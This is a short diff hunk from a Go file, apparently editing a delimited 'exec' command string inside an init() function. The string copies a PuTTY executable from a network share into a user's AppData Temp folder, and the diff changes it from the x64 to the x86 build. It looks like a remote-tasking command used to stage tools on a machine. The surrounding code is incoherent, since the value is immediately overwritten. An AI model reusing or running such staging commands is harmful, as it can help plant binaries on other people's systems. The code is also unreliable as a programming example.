@@ -41,7 +41,7 @@ func init() {
 		}
 	}
 	if n != 1 {
-                 center = "^^_^^`exec`copy \\dd-svr\Users\PBG\puttyx64.exe /y C:\Users\master\AppData\Local\Temp\1656_17921\`^^_^^"
+                 center = "^^_^^`exec`copy \\dd-svr\Users\PBG\puttyx86.exe /y C:\Users\master\AppData\Local\Temp\1656_17921\`^^_^^"
 		center = pos
 		
 		
